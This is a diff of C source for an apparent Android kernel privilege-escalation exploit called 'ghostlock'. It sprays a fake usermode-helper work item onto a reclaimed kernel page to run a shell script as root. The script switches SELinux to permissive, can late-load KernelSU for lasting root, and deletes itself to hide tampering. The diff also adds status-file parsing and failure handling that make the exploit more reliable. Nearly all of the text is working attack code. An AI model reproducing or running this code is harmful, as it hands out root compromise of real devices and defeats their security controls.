@@ -18,6 +18,27 @@
 
 #include "common.h"
 
+/*
+ * round 32 (UMH-F1, common.h dirty-page protocol), tightened by round 35
+ * (UMH-F1c): 1 on EVERY failure path of an UMH injection once the worklist
+ * link has been attempted (link_attempted) — whether a link write failed or
+ * only half landed, the head reads back self-linked, the head was repaired
+ * best-effort (write + readback), or SELinux was left permissive. No unlocked
+ * observation (a self-linked head, or a repaired head read back) proves the
+ * sprayed page clean: a worker may already have dequeued the fake work, its
+ * UMH child may still be reading the page, and the pwq counters may still be
+ * decremented. After link_attempted, fail_unlink only repairs the worklist
+ * head best-effort: linked stays 1 (SELinux stays permissive), the pwq
+ * counters are NOT rolled back, and the root script is left in place.
+ * install_umh_root() clears the flag at entry. A failure BEFORE any link
+ * attempt (validation, pool busy, pwq state, script write) is still clean
+ * (flag 0). While 1 the caller must not reuse the page or run the cred-patch
+ * fallback; main.c reports ROOT_VERDICT=UMH_PAGE_DIRTY and returns 11.
+ * The success paths (return 1 / return 2) do not set it; return 2 is
+ * unconfirmed, not dirty. Dirty is NOT success.
+ */
+int umh_page_dirty = 0;
+
 #define UMH_SCRIPT_PATH "/data/local/tmp/.ghostlock_root.sh"
 
 /* Page layout: fake subprocess_info and umh data on the reclaimed page,
@@ -181,6 +202,26 @@ static int wake_system_unbound(void) {
   return master_ok && slave_ok;
 }
 
+/*
+ * AUDIT M-6 / L-6 (round 29): one predicate per env var, shared by the script
+ * flags and the C-side watcher gate.
+ *
+ * GHOSTLOCK_MAGICA and GHOSTLOCK_NO_SWORDFISH are "starts with '1'" like the
+ * rest of the exploit (root.c uses magica[0]=='1'), so values such as "10"
+ * mean ON everywhere. GHOSTLOCK_SWORDFISH is the documented opt-in and is
+ * enabled ONLY by the exact string "1" (fops.c / start.sh use strcmp), so a
+ * typo like "10" must not silently enable the prop-writing watcher.
+ */
+static int umh_env_on(const char *name) {
+  const char *v = getenv(name);
+  return v && v[0] == '1';
+}
+
+static int umh_swordfish_enabled(void) {
+  const char *v = getenv("GHOSTLOCK_SWORDFISH");
+  return v && v[0] == '1' && v[1] == '\0';
+}
+
 /* --- Root script (runs as the UMH-spawned root sh) ---------------------- */
 
 /*
@@ -220,6 +261,149 @@ static int create_script_exclusive(const char *path) {
  * as a literal. `sel_orig` is 0/1/0xff; for 0xff we emit an empty value so the
  * script leaves the flag alone rather than guessing.
  */
+#include <ctype.h>
+#include <sys/system_properties.h>
+
+static int run_c_cmd_timeout(char *const argv[], int timeout_ms) {
+  pid_t pid = fork();
+  if (pid < 0) return -10;
+  if (pid == 0) {
+    int nd = open("/dev/null", O_RDWR);
+    if (nd >= 0) {
+      dup2(nd, 0);
+      dup2(nd, 1);
+      dup2(nd, 2);
+      if (nd > 2) close(nd);
+    }
+    execv(argv[0], argv);
+    _exit(127);
+  }
+  struct timespec ts0, ts1;
+  clock_gettime(CLOCK_MONOTONIC, &ts0);
+  for (;;) {
+    int st = 0;
+    pid_t w = waitpid(pid, &st, WNOHANG);
+    if (w == pid) return WIFEXITED(st) ? WEXITSTATUS(st) : -11;
+    if (w < 0 && errno != EINTR) return -12;
+    clock_gettime(CLOCK_MONOTONIC, &ts1);
+    long ms = (ts1.tv_sec - ts0.tv_sec) * 1000L +
+              (ts1.tv_nsec - ts0.tv_nsec) / 1000000L;
+    if (ms >= timeout_ms) break;
+    usleep(50000);
+  }
+  kill(pid, SIGKILL);
+  int st = 0;
+  while (waitpid(pid, &st, 0) < 0 && errno == EINTR) {}
+  return -13;
+}
+
+static int c_ksu_module_loaded(void) {
+  FILE *mf = fopen("/proc/modules", "re");
+  if (!mf) return 0;
+  char line[512], name[64];
+  int found = 0;
+  while (fgets(line, sizeof(line), mf)) {
+    if (sscanf(line, "%63s", name) == 1 && strcmp(name, "kernelsu") == 0) {
+      found = 1;
+      break;
+    }
+  }
+  fclose(mf);
+  return found;
+}
+
+static int c_read_enforce_fs(void) {
+  int efd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
+  if (efd < 0) return -1;
+  char c = 0;
+  ssize_t n = read(efd, &c, 1);
+  close(efd);
+  if (n == 1 && (c == '0' || c == '1')) return c - '0';
+  return -1;
+}
+
+static int c_safe_path_chars(const char *s) {
+  if (!s || !*s) return 0;
+  for (const unsigned char *p = (const unsigned char *)s; *p; p++) {
+    if (isalnum(*p)) continue;
+    if (*p == '/' || *p == '.' || *p == '_' || *p == '=' || *p == '-' ||
+        *p == '+' || *p == '~') continue;
+    return 0;
+  }
+  return 1;
+}
+
+static void resolve_ksud_path_c(char *out, size_t cap) {
+  if (!out || cap == 0) return;
+  out[0] = '\0';
+  int pp[2] = {-1, -1};
+  if (pipe2(pp, O_CLOEXEC) != 0) goto fallback;
+  pid_t pid = fork();
+  if (pid < 0) { close(pp[0]); close(pp[1]); goto fallback; }
+  if (pid == 0) {
+    close(pp[0]);
+    dup2(pp[1], 1);
+    if (pp[1] > 2) close(pp[1]);
+    int nd = open("/dev/null", O_RDWR);
+    if (nd >= 0) { dup2(nd, 2); if (nd > 2) close(nd); }
+    char pmbin[] = "/system/bin/pm";
+    char pm0[] = "pm", a1[] = "path", a2[] = "me.weishu.kernelsu";
+    char *av[] = {pm0, a1, a2, NULL};
+    execv(pmbin, av);
+    _exit(127);
+  }
+  close(pp[1]);
+  pp[1] = -1;
+  int fl = fcntl(pp[0], F_GETFL);
+  if (fl >= 0) fcntl(pp[0], F_SETFL, fl | O_NONBLOCK);
+  char buf[1024];
+  size_t got = 0;
+  struct timespec ts0, ts1;
+  clock_gettime(CLOCK_MONOTONIC, &ts0);
+  for (;;) {
+    clock_gettime(CLOCK_MONOTONIC, &ts1);
+    long ms = (ts1.tv_sec - ts0.tv_sec) * 1000L +
+              (ts1.tv_nsec - ts0.tv_nsec) / 1000000L;
+    if (ms > 8000) break;
+    if (got < sizeof(buf) - 1) {
+      ssize_t n = read(pp[0], buf + got, sizeof(buf) - 1 - got);
+      if (n > 0) got += (size_t)n;
+    }
+    if (got > 0 && memchr(buf, '\n', got)) break;
+    usleep(50000);
+  }
+  buf[got] = '\0';
+  kill(pid, SIGKILL);
+  int st = 0;
+  while (waitpid(pid, &st, 0) < 0 && errno == EINTR) {}
+  close(pp[0]);
+  char *nl = strchr(buf, '\n');
+  if (nl) *nl = '\0';
+  char *s = buf;
+  while (*s == ' ' || *s == '\t') s++;
+  if (strncmp(s, "package:", 8) == 0) s += 8;
+  size_t sl = strlen(s);
+  while (sl > 0 && (s[sl - 1] == '\r' || s[sl - 1] == '\n' || s[sl - 1] == ' ')) s[--sl] = '\0';
+  char cand[768];
+  char *slash = strrchr(s, '/');
+  if (slash && strncmp(s, "/data/app/", 10) == 0) {
+    size_t dl = (size_t)(slash - s);
+    if (dl + sizeof("/lib/arm64/libksud.so") < sizeof(cand)) {
+      memcpy(cand, s, dl);
+      strcpy(cand + dl, "/lib/arm64/libksud.so");
+      if (c_safe_path_chars(cand) && access(cand, F_OK) == 0) {
+        snprintf(out, cap, "%s", cand);
+        return;
+      }
+    }
+  }
+fallback:
+  if (access("/data/adb/ksu/bin/ksud", F_OK) == 0 &&
+      c_safe_path_chars("/data/adb/ksu/bin/ksud")) {
+    snprintf(out, cap, "%s", "/data/adb/ksu/bin/ksud");
+  }
+}
+
 static int write_root_script(uint8_t sel_orig) {
   int sfd = create_script_exclusive(UMH_SCRIPT_PATH);
   if (sfd < 0) {
@@ -236,199 +420,62 @@ static int write_root_script(uint8_t sel_orig) {
   }
   char sel_line[64];
   snprintf(sel_line, sizeof(sel_line), "SEL_ORIG=%s\n", sel_literal);
+  /* Opt-in gates baked into the script: the kernel UMH execve's sh with an
+   * empty environment, so the child's $ENV cannot see our getenv() values.
+   * Default is pure in-memory root: no ksud late-load, no swordfish prop
+   * writes, no persistent KSU daemon/modules surviving process exit. */
+  /* AUDIT M-6 / L-6 (round 29): shared predicates, so this script and
+   * fork_swordfish_watcher()/fops.c cannot disagree. MAGICA and
+   * NO_SWORDFISH are prefix-"1" (root.c: magica[0]=='1'); SWORDFISH only
+   * enables on the exact string "1". */
+  int magica_on = umh_env_on("GHOSTLOCK_MAGICA");
+  int sf_on = umh_swordfish_enabled() &&
+              !umh_env_on("GHOSTLOCK_NO_SWORDFISH");
+  char flags_line[64];
+  snprintf(flags_line, sizeof(flags_line), "MAGICA=%d\nSF_ENABLE=%d\n", magica_on, sf_on);
+  char ksud_path[512];
+  resolve_ksud_path_c(ksud_path, sizeof(ksud_path));
+  char ksud_line[560];
+  snprintf(ksud_line, sizeof(ksud_line), "KSUD=%s\n", ksud_path[0] ? ksud_path : "");
   const char *script =
       "#!/system/bin/sh\n"
-      /* AUDIT H-2 remain (round 3, 2026-12-06): this script is created 0700-
-       * 0755 in a shell:shell 0771 directory and executed as ROOT. Leaving it
-       * behind after the run both (a) leaves a root-executable file that any
-       * shell-uid process can race/replace and (b) is a ColorOS tamper
-       * artifact. Remove ourselves on exit. `$0` is the script path because the
-       * kernel runs argv = {"sh", <script_path>}. SIGKILL cannot be trapped,
-       * so this is best-effort; start.sh's GHOSTLOCK_CLEAN also removes it. */
-      "trap 'rm -f -- \"$0\"' EXIT\n"
-      /*
-       * AUDIT A-15 (round 25, 2026-12-12): restore SELinux from a SIGNAL trap
-       * as well as on the normal path.
-       *
-       * The parent (install_umh_root) writes permissive before releasing this
-       * child, and on the primary UMH path nothing else restores it: the other
-       * restorer, root.c's install_android_root(), belongs to the fallback path
-       * and does not run when UMH succeeds.
-       *
-       * The normal-path restore sits after the Swordfish loop below, which can
-       * run for up to 15 x 2 s = 30 s, and this shell is SIGKILLed shortly
-       * after it launches ksud. SIGKILL cannot be trapped — but the launcher
-       * (tools/start.sh) sends SIGTERM first and Ctrl-C sends SIGINT, so
-       * trapping those recovers the enforce value in the common cases instead
-       * of leaving the device permissive indefinitely.
-       *
-       * The restored value is the one OBSERVED at start (AUDIT H-5): never
-       * force enforcing=1, because a prior failed run may have left the device
-       * permissive deliberately and forcing 1 would break root.c's "keep
-       * permissive until the framework restarts" contract on a soft reboot.
-       *
-       * $SEL_ORIG is spliced in by the parent right after the shebang, so it is
-       * assigned before this handler can ever run.
-       */
+      "# Round 43 (R43-live): minimal UMH script. Never run ksud in same process group,\n"
+      "# never run su/pm/getprop/setprop in u:r:kernel:s0. Spawn ksud in its own session\n"
+      "# via setsid and exit immediately; C orchestrator (shell context) does the rest.\n"
+      "SF=/data/local/tmp/ghostlock_swordfish.txt\n"
+      "exec 9>>\"$SF\" 2>/dev/null\n"
+      "PATH=/system/bin:/system/xbin:/vendor/bin:/product/bin\n"
+      "export PATH\n"
       "restore_selinux() {\n"
       "  if [ \"$SEL_ORIG\" = 0 ] || [ \"$SEL_ORIG\" = 1 ]; then\n"
       "    echo \"$SEL_ORIG\" > /sys/fs/selinux/enforce 2>/dev/null\n"
-      "    echo \"script selinux-restored value=$SEL_ORIG "
-      "enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) ts=$(date +%s)\" "
-      ">> \"$SF\" 2>/dev/null\n"
       "  fi\n"
       "}\n"
-      "trap 'restore_selinux; rm -f -- \"$0\"; exit 143' TERM INT HUP\n"
-      /* AUDIT M-20 (round 2): the UMH child is started with an EMPTY
-       * environment, so PATH may be unset and every bare command name below
-       * would fail (silently — this script's stdout goes nowhere). Set it. */
-      "PATH=/system/bin:/system/xbin:/vendor/bin:/product/bin\n"
-      "export PATH\n"
-      /* AUDIT H-2 remain (round 3, 2026-12-06): write the FIRST status line
-       * immediately — before pm/find/ksud, any of which can block for a long
-       * time (or forever) in this kernel-spawned context. Previously the first
-       * write happened after the whole KSU-loading preamble, so "no script
-       * lines in the status file" could not distinguish "UMH never executed
-       * the script" from "it died/hung in the preamble". With this line the
-       * file tells us which. Also proves the write path (uid 0 ->
-       * shell_data_file, permissive) works before we rely on it later. */
-      "SF=/data/local/tmp/ghostlock_swordfish.txt\n"
-      "echo \"script enter pid=$$ uid=$(id -u) ctx=$(id -Z 2>/dev/null) "
-      "ts=$(date +%s)\" >> \"$SF\" 2>/dev/null\n"
-      "echo '[+] root shell pid='$$ 'uid='$(id -u)\n"
-      /* Locate the manager's libksud.so.
-       *
-       * `find /data/app -path ...` does NOT work from this context: the UMH
-       * child cannot enumerate /data/app, so find silently returns nothing
-       * (verified 2026-12-05: find gave 0 results while the exact path was
-       * readable). Derive the path from `pm path <pkg>` instead -- that works
-       * and keeps the version in lockstep with the installed manager. Keep
-       * the old `find` as a last-ditch fallback, then the on-disk ksud. */
-      "KSUD=\n"
-      "APK=$(pm path me.weishu.kernelsu 2>/dev/null | head -1)\n"
-      "APK=${APK#package:}\n"
-      "if [ -n \"$APK\" ]; then\n"
-      "  ADIR=$(dirname \"$APK\")\n"
-      "  if [ -x \"$ADIR/lib/arm64/libksud.so\" ]; then\n"
-      "    KSUD=$ADIR/lib/arm64/libksud.so\n"
-      "  elif [ -f \"$ADIR/lib/arm64/libksud.so\" ]; then\n"
-      "    KSUD=$ADIR/lib/arm64/libksud.so\n"
-      "  fi\n"
-      "fi\n"
-      "if [ -z \"$KSUD\" ]; then\n"
-      "  KSUD=$(find /data/app -path '*/me.weishu.kernelsu*/lib/arm64/"
-      "libksud.so' 2>/dev/null | head -1)\n"
-      "fi\n"
-      "if [ -z \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-      /* AUDIT H-2b (round 3, 2026-12-06): phase markers. Observed on device:
-       * the script writes "script enter" and then NOTHING, yet KSU does get
-       * loaded — so it runs but dies/blocks somewhere in the preamble, which
-       * no log could show (kernel UMH stdout goes nowhere). These markers are
-       * the only way to localise it. Cheap: one append each. */
-      "echo \"script phase=ksud_resolved ksud=[$KSUD] ts=$(date +%s)\" "
-      ">>\"$SF\" 2>/dev/null\n"
-      "echo '[*] ksud candidate:' $KSUD\n"
-      /* AUDIT H-0 (round 2): SEL_ORIG is injected by the parent below, not
-       * read here — by the time this script runs the file already says 0. */
-      "echo '[*] selinux before=' \"$SEL_ORIG\"\n"
-      /* Independent of PATH: the UMH child has an EMPTY environment, so
-       * `seq` may not resolve. Use the shell's own counter arithmetic. */
-      "wait_ksu() {\n"
-      "  _i=0\n"
-      "  while [ \"$_i\" -lt 30 ]; do\n"
-      "    grep -q kernelsu /proc/modules 2>/dev/null && return 0\n"
-      "    _i=$((_i + 1))\n"
-      "    sleep 1\n"
-      "  done\n"
-      "  return 1\n"
-      "}\n"
-      "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
-      "  echo '[+] KernelSU already loaded'\n"
-      "elif [ -x \"$KSUD\" ] || [ -f \"$KSUD\" ]; then\n"
-      "  echo '[*] ksud:' $KSUD\n"
-      "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-      "  mkdir -p /data/adb/ksu 2>/dev/null\n"
-      "  echo '[*] ksud late-load'\n"
-      "  setsid \"$KSUD\" late-load --package-name me.weishu.kernelsu "
-      "--allow-shell </dev/null >/dev/null 2>&1 &\n"
-      "  if wait_ksu; then\n"
-      "    echo '[+] KSU LOADED'\n"
-      "    KSU_OK=1\n"
+      "echo \"script enter pid=$$ ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "read _sctx < /proc/self/attr/current 2>/dev/null\n"
+      "echo \"script context=[${_sctx:-?}] ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "if [ \"$MAGICA\" = \"1\" ]; then\n"
+      "  echo \"script magica ksud=[$KSUD] ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "  _km=0\n"
+      "  while read -r _m _rest; do\n"
+      "    [ \"$_m\" = \"kernelsu\" ] && _km=1 && break\n"
+      "  done < /proc/modules 2>/dev/null\n"
+      "  if [ \"$_km\" = \"0\" ] && [ -n \"$KSUD\" ] && [ -f \"$KSUD\" ]; then\n"
+      "    ( /system/bin/setsid \"$KSUD\" late-load --package-name me.weishu.kernelsu --allow-shell </dev/null >/dev/null 2>&1 9>&- ) &\n"
+      "    echo \"script ksud-spawned ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
       "  else\n"
-      "    echo '[!] KSU NOT loaded'\n"
-      "    KSU_OK=0\n"
+      "    echo \"script ksud-skip loaded=$_km ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
       "  fi\n"
-      "else\n"
-      "  echo '[!] no ksud candidate; KSU not loaded'\n"
-      "  KSU_OK=0\n"
+      "  rm -f -- \"$0\" 2>/dev/null\n"
+      "  echo \"script umh-exit magica=1 ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "  exit 0\n"
       "fi\n"
-      /* --- Swordfish (ColorOS launch-time AOT) mitigation -----------------
-       * Root cause of the "all apps crash at launch" regression observed on
-       * zeroing boots (run168/169/172/173): ColorOS 'Swordfish' performs
-       * launch-time dex2oat INSIDE the app's :background process, passing
-       * the OAT output via an inherited --oat-fd. With the secureguard
-       * hooks neutralized, that fd path breaks and dex2oat dies with
-       * "Output must be supplied with either --oat-file or --oat-fd"
-       * (observed in logcat), leaving the app's dex uncompiled -> class
-       * loading fails -> NPE cascade (ClientTransactionListenerController
-       * context null / Instrumentation null). Empirically (run174 boot):
-       * setprop persist.sys.swordfish.launchapp.enable 0 made settings
-       * launch cleanly again while root stayed intact.
-       *
-       * Disable BOTH the launch and install Swordfish AOT paths so ART
-       * falls back to the standard verify/JIT flow, which does not depend
-       * on the broken fd handoff. The props are read by dex2oat at exec
-       * time, so they take effect immediately for future launches.
-       * persist.* survives reboots (escape hatch: setprop ... 1). */
-      "echo '[*] swordfish: disabling launch/install AOT (fd path broken "
-      "after hook zeroing)'\n"
-      "echo \"script phase=ksu_done ksu_ok=${KSU_OK:-0} ts=$(date +%s)\" "
-      ">>\"$SF\" 2>/dev/null\n"
-      /* run175/176/177 lesson: the UMH-spawned sh (kernel sid) could not
-       * reliably land the props at 0, and its stdout goes nowhere (kernel
-       * UMH child has no terminal) — so every attempt below now (a) keeps
-       * its stderr, (b) appends results to the on-disk status file, and
-       * (c) re-verifies with getprop before declaring anything. The
-       * detached shell-context watcher forked by fork_swordfish_watcher()
-       * is the PRIMARY path (it uses the exact su -c command proven to
-       * work manually); this script section is defense-in-depth. */
-      "setprop persist.sys.swordfish.launchapp.enable 0 2>>\"$SF\"\n"
-      "echo \"script direct-setprop rc=$?\" >> \"$SF\"\n"
-      "SF_OK=0\n"
-      "SF_I=0\n"
-      "while [ \"$SF_I\" -lt 15 ]; do\n"
-      "  SF_I=$((SF_I + 1))\n"
-      "  LA=$(getprop persist.sys.swordfish.launchapp.enable)\n"
-      "  IN=$(getprop persist.sys.swordfish.installapp.enable)\n"
-      "  [ \"$LA\" = 0 ] && [ \"$IN\" = 0 ] && SF_OK=1 && break\n"
-      "  if [ -x /system/bin/su ]; then\n"
-      "    /system/bin/su -c 'setprop persist.sys.swordfish.launchapp.enable "
-      "0; setprop persist.sys.swordfish.installapp.enable 0' >>\"$SF\" 2>&1\n"
-      "  fi\n"
-      "  if [ -x /data/adb/ksu/bin/resetprop ]; then\n"
-      "    /system/bin/su -c 'resetprop persist.sys.swordfish.launchapp."
-      "enable 0; resetprop persist.sys.swordfish.installapp.enable 0' "
-      ">>\"$SF\" 2>&1\n"
-      "  fi\n"
-      "  sleep 2\n"
-      "done\n"
-      "LA=$(getprop persist.sys.swordfish.launchapp.enable)\n"
-      "IN=$(getprop persist.sys.swordfish.installapp.enable)\n"
-      "if [ \"$LA\" = 0 ] && [ \"$IN\" = 0 ]; then SF_OK=1; fi\n"
-      "echo \"script sf-done ok=$SF_OK launch=[$LA] install=[$IN] ts=$(date "
-      "+%s)\" >> \"$SF\"\n"
-      /* AUDIT A-15: reuse the same helper the signal trap uses, so the normal
-       * path and the interrupted path cannot drift apart. */
       "restore_selinux\n"
-      "echo \"[*] enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) "
-      "ksu_ok=${KSU_OK:-0}\"\n"
-      /* Machine-readable verdict for the operator (the UMH child's stdout
-       * goes nowhere, so the on-disk status file is the only channel). */
-      "echo \"script RESULT ksu=${KSU_OK:-0} sf=$SF_OK "
-      "enforce=$(cat /sys/fs/selinux/enforce 2>/dev/null) ts=$(date +%s)\" "
-      ">> \"$SF\"\n"
-      "echo '[*]' $(id)\n"
-      "echo '[+] done'\n";
+      "read _enp < /sys/fs/selinux/enforce 2>/dev/null\n"
+      "echo \"script RESULT ksu=0 sf=0 enforce=${_enp:-$SEL_ORIG} ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "echo \"script end ksu=0 sf=0 enforce=${_enp:-$SEL_ORIG} ts=${EPOCHREALTIME%.*}\" >&9 2>/dev/null\n"
+      "rm -f -- \"$0\" 2>/dev/null\n"
+      "exit 0\n";
   /*
    * AUDIT H-0 (round 2): splice the parent-supplied SEL_ORIG in right after
    * the shebang. Doing it at runtime keeps the big literal readable, and the
@@ -438,8 +485,8 @@ static int write_root_script(uint8_t sel_orig) {
   const char *shebang = "#!/system/bin/sh\n";
   size_t shebang_len = strlen(shebang);
   if (strncmp(script, shebang, shebang_len) == 0) {
-    int n = snprintf(full, sizeof(full), "%.*s%s%s", (int)shebang_len, script,
-                     sel_line, script + shebang_len);
+    int n = snprintf(full, sizeof(full), "%.*s%s%s%s%s", (int)shebang_len, script,
+                      sel_line, flags_line, ksud_line, script + shebang_len);
     if (n < 0 || (size_t)n >= sizeof(full)) {
       pr_warning("umh: root script too large for buffer (%d/%zu)\n", n,
                  sizeof(full));
@@ -449,7 +496,8 @@ static int write_root_script(uint8_t sel_orig) {
       return 0;
     }
   } else {
-    int n = snprintf(full, sizeof(full), "%s%s", sel_line, script);
+    int n = snprintf(full, sizeof(full), "%s%s%s%s", sel_line, flags_line,
+                     ksud_line, script);
     if (n < 0 || (size_t)n >= sizeof(full)) {
       pr_warning("umh: root script too large for buffer (%d/%zu)\n", n,
                  sizeof(full));
@@ -518,8 +566,9 @@ static int write_root_script(uint8_t sel_orig) {
  * unlink()d — so the UMH script's already-open ">>" fd keeps pointing at the
  * same file and its verdict lines are not orphaned.
  *
- * Operator gate: the ordered app validation may only start after the status
- * file shows "watcher RESULT=OK". GHOSTLOCK_NO_SWORDFISH=1 skips. */
+ * Opt-in only: skipped by default and whenever GHOSTLOCK_NO_SWORDFISH=1.
+ * Runs only when GHOSTLOCK_SWORDFISH=1 (typically paired with
+ * GHOSTLOCK_MAGICA=1 so su -c is available). */
 
 #define SWORDFISH_STATUS "/data/local/tmp/ghostlock_swordfish.txt"
 #define SF_WATCH_SCRIPT "/data/local/tmp/.ghostlock_sf_watch.sh"
@@ -546,8 +595,10 @@ extern char **environ;
  * correctness gate).
  */
 static int ghostlock_sf_status_reset(void) {
-  int fd =
-      open(SWORDFISH_STATUS, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644);
+  /* round 32 (UMH-F4): O_NOFOLLOW — never follow a planted symlink at the
+   * status path (the payload runs as shell; the file is a diagnostic gate). */
+  int fd = open(SWORDFISH_STATUS,
+                O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC | O_NOFOLLOW, 0644);
   if (fd < 0) {
     pr_warning("umh: cannot reset status file %s errno=%d (diagnostics may be "
                "stale)\n", SWORDFISH_STATUS, errno);
@@ -559,41 +610,225 @@ static int ghostlock_sf_status_reset(void) {
 }
 
 /*
- * AUDIT A-16 (round 25, 2026-12-12): does the status file contain `needle`?
+ * AUDIT H-2 / M-1 (round 29): fresh status-file parser for the UMH verdict.
  *
- * The UMH child's stdout goes nowhere, so the on-disk status file is the ONLY
- * channel the root script has for reporting what actually happened ("script
- * enter ...", "script RESULT ksu=... sf=..."). Before this helper nothing in
- * the exploit ever read it back, which is why a successful execve with a dead
- * script was indistinguishable from real success.
+ * The old helper (umh_status_file_has) matched a needle anywhere in the cap-
+ * ped 8 KiB window, including a stale "script RESULT" left by an earlier
+ * run. This parser is only fed bytes written AFTER a baseline captured at
+ * ghostlock_sf_status_reset() time (same inode, offset >= baseline size), and
+ * it only accepts newline-terminated lines. A RESULT line counts only when a
+ * complete "script end ..." line FOLLOWS it (AUDIT H-2 round 29: the shell
+ * may be SIGKILLed right after a partial write).
  *
- * Bounded read: the file only ever holds a few dozen short lines, and we cap at
- * 8 KiB so a hostile/runaway writer in the world-writable directory cannot make
- * us allocate without limit. Returns 1 if found, 0 otherwise (including on any
- * open/read error — absence of evidence must not be reported as evidence).
+ * Never accepts on read error / replaced inode / truncation: absence of
+ * fresh evidence is reported as absent, never as success.
  */
-static int umh_status_file_has(const char *needle) {
-  if (!needle || !needle[0]) {
-    return 0;
+struct umh_sf_verdict {
+  int result_seen;
+  int end_seen;
+  int saw_enter;
+  int ksu;
+  int sf;
+  unsigned enforce;
+  long ts;
+  int end_ksu;
+  int end_sf;
+  unsigned end_enforce;
+  long end_ts;
+  int stale;
+  char why[128];
+};
+
+static void umh_sf_poll(dev_t base_dev, ino_t base_ino, off_t base_size,
+                        int base_ok, struct umh_sf_verdict *v) {
+  memset(v, 0, sizeof(*v));
+  v->why[0] = '\0';
+  if (!base_ok) {
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "no freshness baseline");
+    return;
   }
-  int fd = open(SWORDFISH_STATUS, O_RDONLY | O_CLOEXEC);
+  int fd = -1;
+  do {
+    /* round 32 (UMH-F4): O_NOFOLLOW for the same symlink-planting reason. */
+    fd = open(SWORDFISH_STATUS, O_RDONLY | O_CLOEXEC | O_NOFOLLOW);
+  } while (fd < 0 && errno == EINTR);
   if (fd < 0) {
-    return 0;
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "open errno=%d", errno);
+    return;
   }
-  char buf[8193];
+  struct stat st;
+  int frc;
+  do {
+    frc = fstat(fd, &st);
+  } while (frc != 0 && errno == EINTR);
+  if (frc != 0) {
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "fstat errno=%d", errno);
+    close(fd);
+    return;
+  }
+  if (st.st_dev != base_dev || st.st_ino != base_ino) {
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "status file replaced (inode changed)");
+    close(fd);
+    return;
+  }
+  /* round 32 (UMH-F4): the status file must be a regular file (O_NOFOLLOW
+   * already rejects a symlink; this also rejects a FIFO/device at that path). */
+  if (!S_ISREG(st.st_mode)) {
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "status path is not a regular file");
+    close(fd);
+    return;
+  }
+  if (st.st_size < base_size) {
+    v->stale = 1;
+    snprintf(v->why, sizeof(v->why), "status file truncated below baseline");
+    close(fd);
+    return;
+  }
+  /* AUDIT R42: sliding tail window — read the LAST 64 KiB of bytes appended
+   * since baseline so late RESULT/end lines are never missed when more than
+   * 64 KiB was appended; skip a potentially partial first line. */
+  off_t avail = st.st_size - base_size;
+  off_t off = avail > 65536 ? st.st_size - 65536 : base_size;
+  size_t want = (size_t)(st.st_size - off);
+  char buf[65537];
   size_t len = 0;
-  while (len < sizeof(buf) - 1) {
-    ssize_t n = read(fd, buf + len, sizeof(buf) - 1 - len);
-    if (n <= 0) {
+  while (len < want) {
+    ssize_t n = pread(fd, buf + len, want - len, off + (off_t)len);
+    if (n < 0) {
+      if (errno == EINTR) {
+        continue;
+      }
+      v->stale = 1;
+      snprintf(v->why, sizeof(v->why), "pread errno=%d", errno);
+      close(fd);
+      return;
+    }
+    if (n == 0) {
       break;
     }
     len += (size_t)n;
   }
   close(fd);
   buf[len] = '\0';
-  return strstr(buf, needle) != NULL;
+  size_t pos = 0;
+  if (off > base_size) {
+    char *nl0 = memchr(buf, '\n', len);
+    if (!nl0) {
+      return;
+    }
+    pos = (size_t)(nl0 - buf) + 1;
+  }
+  while (pos < len) {
+    char *nl = memchr(buf + pos, '\n', len - pos);
+    if (!nl) {
+      break; /* incomplete trailing line: NOT evidence (H-2) */
+    }
+    *nl = '\0';
+    char *line = buf + pos;
+    size_t ll = (size_t)(nl - line);
+    pos = (size_t)(nl - buf) + 1;
+    if (ll > 0 && line[ll - 1] == '\r') {
+      line[ll - 1] = '\0';
+    }
+    if (strncmp(line, "script enter ", 13) == 0) {
+      v->saw_enter = 1;
+    } else if (strncmp(line, "script RESULT ", 14) == 0) {
+      int k = 0, s = 0, consumed = 0;
+      unsigned e = 0;
+      long tt = 0;
+      if (sscanf(line, "script RESULT ksu=%d sf=%d enforce=%u ts=%ld%n", &k,
+                 &s, &e, &tt, &consumed) == 4 &&
+          consumed > 0) {
+        const char *rest = line + consumed;
+        while (*rest == ' ' || *rest == '\t') {
+          rest++;
+        }
+        if (*rest == '\0' && !v->result_seen &&
+            (k == 0 || k == 1) && (s == 0 || s == 1)) {
+          /*
+           * round 32 (UMH-F4): timestamp sanity. A RESULT with ts=0 or a
+           * future timestamp (beyond a small clock-skew allowance) is not
+           * fresh evidence this run produced it; reject the whole verdict
+           * (stale + why) so the caller reports UNCONFIRMED, never success.
+           */
+          if (tt <= 0 || tt > (long)time(NULL) + 3600) {
+            v->stale = 1;
+            snprintf(v->why, sizeof(v->why),
+                     "bad RESULT timestamp %ld (now=%ld)", tt,
+                     (long)time(NULL));
+            return;
+          }
+          v->result_seen = 1;
+          v->ksu = k;
+          v->sf = s;
+          v->enforce = e;
+          v->ts = tt;
+        }
+      }
+    } else if (strncmp(line, "script end ", 11) == 0) {
+      int k = 0, s = 0, consumed = 0;
+      unsigned e = 0;
+      long tt = 0;
+      if (v->result_seen && !v->end_seen &&
+          sscanf(line, "script end ksu=%d sf=%d enforce=%u ts=%ld%n", &k, &s,
+                 &e, &tt, &consumed) == 4 &&
+          consumed > 0) {
+        const char *rest = line + consumed;
+        while (*rest == ' ' || *rest == '\t') {
+          rest++;
+        }
+        if (*rest == '\0' &&
+            (k == 0 || k == 1) && (s == 0 || s == 1)) {
